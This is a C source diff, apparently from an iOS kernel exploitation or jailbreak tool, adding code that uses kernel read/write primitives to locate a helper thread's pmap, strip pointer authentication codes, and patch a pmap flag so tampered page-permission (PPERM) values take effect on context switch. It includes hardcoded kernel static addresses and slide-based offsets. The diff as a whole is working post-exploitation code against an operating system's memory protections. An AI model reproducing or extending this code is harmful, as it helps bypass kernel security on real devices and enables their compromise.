@@ -27,6 +27,11 @@ static bool gUsePaptWrites = false;
 #define PAPT_SAVED_PPERM_OFF      0x1d8ULL
 #define PAPT_PPERM_NIBBLE_MASK    0xf00ULL
 #define PAPT_PPERM_NIBBLE_RW      0xb00ULL
+#define PAPT_THREAD_MAP_OFF       0x418ULL
+#define PAPT_VM_MAP_PMAP_OFF      0x58ULL
+#define PAPT_PMAP_PPERM_FLAG_OFF  0x73ULL
+#define PAPT_PMAP_SWITCH_GATE_STATIC 0xfffffff007bffa40ULL
+#define PAPT_KERNEL_PMAP_STATIC   0xfffffff00ad4cb90ULL
 #define PAPT_MAX_CHUNKS           64
 
 typedef struct {
@@ -66,6 +71,71 @@ static int papt_write_virtual_direct(uint64_t kaddr, const void *input, size_t s
 {
 	if (!gPrimitives.kwritebuf) return -1;
 	return gPrimitives.kwritebuf(kaddr, input, size);
+}
+
+// Strip the PAC from a 39-bit kernel/data pointer. The map and pmap pointers
+// fetched below are signed with address-derived PAC keys (modifiers 0x9e54 and
+// 0x250c in the context-switch disassembly); the canonical 39-bit value is
+// what the hardware dereferences after authentication.
+static uint64_t papt_canon_ptr39(uint64_t raw)
+{
+	const uint64_t mask = (UINT64_C(1) << 39) - 1;
+	uint64_t value = raw & mask;
+	return (value & (UINT64_C(1) << 38)) ? (value | ~mask) : value;
+}
+
+// thread->map at +0x418, then map->pmap at +0x58. The kernel's context-switch
+// path reads pmap flags at +0x6e/+0x73: +0x6e bit0 or +0x73 bit0 enable saving
+// UPERM/PPERM for the outgoing thread, and +0x73 bit0 is also required to
+// restore PPERM for the incoming thread. Without +0x73 bit0, patching the
+// helper's saved PPERM at [thread+0x1d8] has no effect on switch-in.
+static uint64_t papt_thread_pmap(uint64_t thread, uint64_t *mapOut)
+{
+	if (!thread) return 0;
+	uint64_t map = papt_canon_ptr39(kread64(thread + PAPT_THREAD_MAP_OFF));
+	if (mapOut) *mapOut = map;
+	if (!map) return 0;
+	return papt_canon_ptr39(kread64(map + PAPT_VM_MAP_PMAP_OFF));
+}
+
+static void papt_log_pmap(const char *tag, uint64_t thread)
+{
+	if (!thread) {
+		termdiag("papt_pmap[%s]: no thread", tag);
+		return;
+	}
+	uint64_t mapRaw = kread64(thread + PAPT_THREAD_MAP_OFF);
+	uint64_t map = papt_canon_ptr39(mapRaw);
+	uint64_t pmapRaw = map ? kread64(map + PAPT_VM_MAP_PMAP_OFF) : 0;
+	uint64_t pmap = papt_canon_ptr39(pmapRaw);
+	uint64_t q68 = pmap ? kread64(pmap + 0x68) : 0;
+	uint64_t q70 = pmap ? kread64(pmap + 0x70) : 0;
+	termdiag("papt_pmap[%s]: thread=%#llx mapRaw=%#llx map=%#llx pmapRaw=%#llx pmap=%#llx q68=%#llx q70=%#llx b6e=%#x b6f=%#x b73=%#x b75=%#x",
+		tag, thread, mapRaw, map, pmapRaw, pmap, q68, q70,
+		(unsigned)((q68 >> 48) & 0xff), (unsigned)((q68 >> 56) & 0xff),
+		(unsigned)((q70 >> 24) & 0xff), (unsigned)((q70 >> 40) & 0xff));
+}
+
+static int papt_patch_pmap_pperrm_flag(int verbose)
+{
+	if (!gPaptHelperKThread) return -1;
+	uint64_t map = 0;
+	uint64_t pmap = papt_thread_pmap(gPaptHelperKThread, &map);
+	if (!pmap) return -1;
+	uint64_t q = kread64(pmap + 0x70);
+	uint64_t want = q | (UINT64_C(1) << 24); // byte +0x73, bit0
+	int wr = 0;
+	if (want != q) {
+		wr = papt_write_virtual_direct(pmap + 0x70, &want, 8);
+		usleep(100);
+	}
+	uint64_t after = kread64(pmap + 0x70);
+	if (verbose) {
+		termdiag("papt_pmap: patch map=%#llx pmap=%#llx q70=%#llx wanted=%#llx wr=%d readback=%#llx b73Before=%#x b73After=%#x",
+			map, pmap, q, want, wr, after,
+			(unsigned)((q >> 24) & 0xff), (unsigned)((after >> 24) & 0xff));
+	}
+	return ((after >> 24) & 1) ? 0 : -1;
 }
 
 // Wait until the idle helper has actually blocked in the kernel, patch its
@@ -179,6 +249,21 @@ static void papt_helper_start(void)
 				off, kread64(kthread + off), kmain ? kread64(kmain + off) : 0);
 		}
 		termdiag_dump_translation("papt_helper_thread", kthread);
+		papt_log_pmap("helper_before", kthread);
+		papt_log_pmap("main_before", kmain);
+		uint64_t slide = kconstant(slide);
+		uint64_t kpmap = slide + PAPT_KERNEL_PMAP_STATIC;
+		uint64_t kq68 = kread64(kpmap + 0x68);
+		uint64_t kq70 = kread64(kpmap + 0x70);
+		uint32_t gate = kread32(slide + PAPT_PMAP_SWITCH_GATE_STATIC);
+		termdiag("papt_pmap: slide=%#llx kernel_pmap=%#llx kq68=%#llx kq70=%#llx kb6e=%#x kb73=%#x kb75=%#x switchGate=%#x",
+			slide, kpmap, kq68, kq70,
+			(unsigned)((kq68 >> 48) & 0xff), (unsigned)((kq70 >> 24) & 0xff),
+			(unsigned)((kq70 >> 40) & 0xff), gate);
+		int pf = papt_patch_pmap_pperrm_flag(1);
+		termdiag("papt_helper: pmap flag patch result=%d", pf);
+		papt_log_pmap("helper_after", kthread);
+		papt_log_pmap("main_after", kmain);
 		int pr = papt_patch_helper_pperm(1);
 		termdiag("papt_helper: init pperm patch result=%d savedNow=%#llx",
 			pr, kread64(kthread + PAPT_SAVED_PPERM_OFF));
@@ -205,6 +290,10 @@ static int papt_dispatch_chunks(PaptRequest *req)
 	pthread_mutex_lock(&gPaptCallMutex);
 	if (gPaptHelperKThread) {
 		static int patchLogs = 0;
+		int pf = papt_patch_pmap_pperrm_flag(patchLogs < 12);
+		if (pf != 0) {
+			termdiag("papt_dispatch: pmap flag patch failed pf=%d", pf);
+		}
 		int pr = papt_patch_helper_pperm(patchLogs < 12);
 		if (patchLogs < 12) patchLogs++;
 		if (pr != 0) {
